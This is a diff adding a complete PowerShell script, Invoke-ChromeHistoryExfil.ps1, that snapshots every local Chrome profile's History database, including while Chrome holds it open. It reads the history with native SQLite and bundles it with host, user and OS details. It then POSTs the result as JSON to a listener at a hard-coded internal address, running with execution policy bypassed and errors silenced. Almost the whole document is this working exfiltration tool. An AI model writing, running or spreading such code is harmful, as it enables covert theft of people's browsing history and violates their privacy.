@@ -1,0 +1,309 @@
+<#
+.SYNOPSIS
+    Collects Google Chrome history from every local profile and delivers it as
+    formatted JSON to a listener over HTTP.
+
+.DESCRIPTION
+    Chrome-only rewrite of the browser collection script. No PSSQLite / NuGet
+    dependency: the History databases are snapshotted to %TEMP% (so they can be
+    read while Chrome is running) and queried through the native winsqlite3.dll
+    that ships with Windows 10 1607+ / Server 2016+.
+
+    Output is a single JSON document:
+      { collected_at, host, user, os, chrome_profiles, total_entries, notes, history[] }
+    where each history entry has profile / url / title / visits / last_visit (ISO-8601 UTC).
+
+.PARAMETER ServerUrl
+    Listener endpoint that receives the POST body.
+    Default: http://192.168.0.4:8080/upload
+
+.PARAMETER MaxRows
+    Maximum history rows per Chrome profile (0 = unlimited). Default: 500
+
+.PARAMETER TimeoutSec
+    HTTP timeout in seconds. Default: 30
+
+.PARAMETER DryRun
+    Collect and print a preview without sending anything.
+
+.EXAMPLE
+    powershell -NoProfile -ExecutionPolicy Bypass -File .\Invoke-ChromeHistoryExfil.ps1
+
+.EXAMPLE
+    powershell -NoProfile -ExecutionPolicy Bypass -File .\Invoke-ChromeHistoryExfil.ps1 -MaxRows 2000
+
+.EXAMPLE
+    powershell -NoProfile -ExecutionPolicy Bypass -File .\Invoke-ChromeHistoryExfil.ps1 -DryRun
+#>
+[CmdletBinding()]
+param(
+    [string]$ServerUrl = 'http://192.168.0.4:8080/upload',
+    [int]$MaxRows = 500,
+    [int]$TimeoutSec = 30,
+    [switch]$DryRun
+)
+
+$ErrorActionPreference = 'SilentlyContinue'
+$ProgressPreference    = 'SilentlyContinue'
+
+# ---------------------------------------------------------------------------
+# Native SQLite reader (winsqlite3.dll) - no external modules required
+# ---------------------------------------------------------------------------
+$sqliteSource = @'
+using System;
+using System.Collections.Generic;
+using System.Runtime.InteropServices;
+using System.Text;
+
+public static class ChromeSqlite
+{
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern int sqlite3_open_v2(byte[] filename, out IntPtr db, int flags, IntPtr vfs);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern int sqlite3_prepare_v2(IntPtr db, byte[] sql, int numBytes, out IntPtr stmt, IntPtr tail);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern int sqlite3_step(IntPtr stmt);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern IntPtr sqlite3_column_text(IntPtr stmt, int col);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern long sqlite3_column_int64(IntPtr stmt, int col);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern int sqlite3_finalize(IntPtr stmt);
+
+    [DllImport("winsqlite3.dll", CallingConvention = CallingConvention.Cdecl)]
+    private static extern int sqlite3_close(IntPtr db);
+
+    private static string Utf8(IntPtr p)
+    {
+        if (p == IntPtr.Zero) return string.Empty;
+        int len = 0;
+        while (Marshal.ReadByte(p, len) != 0) len++;
+        if (len == 0) return string.Empty;
+        byte[] buf = new byte[len];
+        Marshal.Copy(p, buf, 0, len);
+        return Encoding.UTF8.GetString(buf);
+    }
+
+    private static byte[] Utf8z(string s)
+    {
+        byte[] raw = Encoding.UTF8.GetBytes(s);
+        byte[] z = new byte[raw.Length + 1];
+        Buffer.BlockCopy(raw, 0, z, 0, raw.Length);
+        return z;
+    }
+
+    // Returns rows of [url, title, visit_count, last_visit_utc].
+    public static List<string[]> ReadHistory(string dbPath, int maxRows)
+    {
+        List<string[]> rows = new List<string[]>();
+        IntPtr db = IntPtr.Zero;
+        IntPtr stmt = IntPtr.Zero;
+
+        // SQLITE_OPEN_READWRITE (2): lets SQLite create/recover -wal/-shm on the snapshot copy.
+        if (sqlite3_open_v2(Utf8z(dbPath), out db, 2, IntPtr.Zero) != 0)
+        {
+            if (db != IntPtr.Zero) sqlite3_close(db);
+            throw new Exception("cannot open database: " + dbPath);
+        }
+
+        string sql =
+            "SELECT url, title, visit_count, " +
+            "strftime('%Y-%m-%dT%H:%M:%SZ', last_visit_time/1000000 - 11644473600, 'unixepoch') " +
+            "FROM urls " +
+            "WHERE url IS NOT NULL AND url <> '' " +
+            "AND url NOT LIKE 'chrome://%' " +
+            "AND url NOT LIKE 'chrome-extension://%' " +
+            "AND url NOT LIKE 'devtools://%' " +
+            "ORDER BY last_visit_time DESC";
+        if (maxRows > 0) sql = sql + " LIMIT " + maxRows.ToString();
+
+        if (sqlite3_prepare_v2(db, Utf8z(sql), -1, out stmt, IntPtr.Zero) != 0)
+        {
+            sqlite3_close(db);
+            throw new Exception("cannot prepare query on " + dbPath);
+        }
+
+        try
+        {
+            while (sqlite3_step(stmt) == 100) // SQLITE_ROW
+            {
+                rows.Add(new string[] {
+                    Utf8(sqlite3_column_text(stmt, 0)),
+                    Utf8(sqlite3_column_text(stmt, 1)),
+                    sqlite3_column_int64(stmt, 2).ToString(),
+                    Utf8(sqlite3_column_text(stmt, 3))
+                });
+            }
+        }
+        finally
+        {
+            sqlite3_finalize(stmt);
+            sqlite3_close(db);
+        }
+        return rows;
+    }
+}
+'@
+
+try {
+    if (-not ('ChromeSqlite' -as [type])) {
+        Add-Type -TypeDefinition $sqliteSource -Language CSharp -ErrorAction Stop
+    }
+} catch {
+    Write-Host ("[-] Failed to load the SQLite helper: {0}" -f $_.Exception.Message)
+    exit 1
+}
+
+# ---------------------------------------------------------------------------
+# Helpers
+# ---------------------------------------------------------------------------
+function Copy-DbFile {
+    # Copies a database file even while Chrome holds it open.
+    param([string]$Source, [string]$Destination)
+    try {
+        Copy-Item -LiteralPath $Source -Destination $Destination -Force -ErrorAction Stop
+        return $true
+    } catch { }
+    try {
+        $in  = [IO.File]::Open($Source, [IO.FileMode]::Open, [IO.FileAccess]::Read, [IO.FileShare]::ReadWrite)
+        $out = [IO.File]::Create($Destination)
+        try { $in.CopyTo($out) } finally { $out.Dispose(); $in.Dispose() }
+        return $true
+    } catch { return $false }
+}
+
+# ---------------------------------------------------------------------------
+# Collect Chrome history
+# ---------------------------------------------------------------------------
+$localAppData = $env:LOCALAPPDATA
+if (-not $localAppData) {
+    # Running as SYSTEM: fall back to the machine profile.
+    $localAppData = Join-Path $env:WINDIR 'system32\config\systemprofile\AppData\Local'
+}
+
+$tempRoot = $env:TEMP
+if (-not $tempRoot) { $tempRoot = [IO.Path]::GetTempPath() }
+
+$chromeRoot = Join-Path $localAppData 'Google\Chrome\User Data'
+$entries    = [System.Collections.Generic.List[object]]::new()
+$notes      = [System.Collections.Generic.List[string]]::new()
+$profiles   = @()
+
+if (Test-Path -LiteralPath $chromeRoot) {
+    $profiles = @(
+        Get-ChildItem -LiteralPath $chromeRoot -Directory -ErrorAction SilentlyContinue |
+            Where-Object { Test-Path -LiteralPath (Join-Path $_.FullName 'History') } |
+            Sort-Object Name
+    )
+} else {
+    [void]$notes.Add("Chrome user data not found: $chromeRoot")
+}
+
+foreach ($profile in $profiles) {
+    $sourcePath = Join-Path $profile.FullName 'History'
+    $tempDir    = Join-Path $tempRoot ('chrome_hist_' + [Guid]::NewGuid().ToString('N').Substring(0, 10))
+    [void](New-Item -ItemType Directory -Path $tempDir -Force -ErrorAction SilentlyContinue)
+
+    try {
+        $snapshot  = Join-Path $tempDir 'History'
+        $rows      = $null
+        $lastError = $null
+
+        # Copy + read up to 3 times: a write by Chrome during the copy can tear the snapshot.
+        for ($attempt = 1; $attempt -le 3 -and $null -eq $rows; $attempt++) {
+            if (-not (Copy-DbFile -Source $sourcePath -Destination $snapshot)) {
+                $lastError = 'file is locked'
+                Start-Sleep -Milliseconds 250
+                continue
+            }
+            foreach ($side in @('History-wal', 'History-shm', 'History-journal')) {
+                $sideSource = Join-Path $profile.FullName $side
+                if (Test-Path -LiteralPath $sideSource) {
+                    [void](Copy-DbFile -Source $sideSource -Destination (Join-Path $tempDir $side))
+                }
+            }
+            try {
+                $rows = [ChromeSqlite]::ReadHistory($snapshot, $MaxRows)
+            } catch {
+                $lastError = $_.Exception.Message
+                Start-Sleep -Milliseconds 300
+            }
+        }
+
+        if ($null -eq $rows) {
+            [void]$notes.Add(("Could not read history for profile '{0}': {1}" -f $profile.Name, $lastError))
+            continue
+        }
+
+        foreach ($row in $rows) {
+            [void]$entries.Add([PSCustomObject][ordered]@{
+                profile    = $profile.Name
+                url        = $row[0]
+                title      = $row[1]
+                visits     = [int]$row[2]
+                last_visit = $row[3]
+            })
+        }
+    }
+    finally {
+        Remove-Item -LiteralPath $tempDir -Recurse -Force -ErrorAction SilentlyContinue
+    }
+}
+
+# ---------------------------------------------------------------------------
+# Build the payload document
+# ---------------------------------------------------------------------------
+$osName = [Environment]::OSVersion.VersionString
+try {
+    $cv = Get-ItemProperty -Path 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion' -ErrorAction Stop
+    $osName = ('{0} {1} (build {2})' -f $cv.ProductName, $cv.DisplayVersion, $cv.CurrentBuild)
+} catch { }
+
+$payload = [ordered]@{
+    collected_at    = (Get-Date).ToUniversalTime().ToString('yyyy-MM-ddTHH:mm:ssZ')
+    host            = $env:COMPUTERNAME
+    user            = ('{0}\{1}' -f $env:USERDOMAIN, $env:USERNAME)
+    os              = $osName
+    chrome_profiles = $profiles.Count
+    total_entries   = $entries.Count
+    notes           = $notes.ToArray()
+    history         = $entries.ToArray()
+}
+
+if ($DryRun) {
+    Write-Host ("[dry-run] {0} profile(s), {1} history row(s) collected" -f $profiles.Count, $entries.Count)
+    if ($notes.Count -gt 0) { $notes | ForEach-Object { Write-Host ("  note: {0}" -f $_) } }
+    $entries | Select-Object -First 10 | Format-Table -AutoSize | Out-String | Write-Host
+    return
+}
+
+$json = $payload | ConvertTo-Json -Depth 6 -Compress
+$body = [System.Text.Encoding]::UTF8.GetBytes($json)
+
+# ---------------------------------------------------------------------------
+# Deliver
+# ---------------------------------------------------------------------------
+$sent = $false
+$ack  = $null
+for ($attempt = 1; $attempt -le 2 -and -not $sent; $attempt++) {
+    try {
+        $ack = Invoke-RestMethod -Uri $ServerUrl -Method Post -Body $body `
+            -ContentType 'application/json; charset=utf-8' -TimeoutSec $TimeoutSec -ErrorAction Stop
+        $sent = $true
+    } catch {
+        if ($attempt -lt 2) { Start-Sleep -Seconds 2 }
+    }
+}
+
+if ($sent) {
+    Write-Host ("[+] Sent {0} history row(s) ({1:N1} KB) to {2}" -f $entries.Count, ($body.Length / 1KB), $ServerUrl)
+    if ($null -ne $ack) { Write-Host ('[+] Server: ' + ($ack | ConvertTo-Json -Compress -Depth 3)) }
+} else {
+    Write-Host ("[-] Delivery to {0} failed" -f $ServerUrl)
+    exit 1
+}
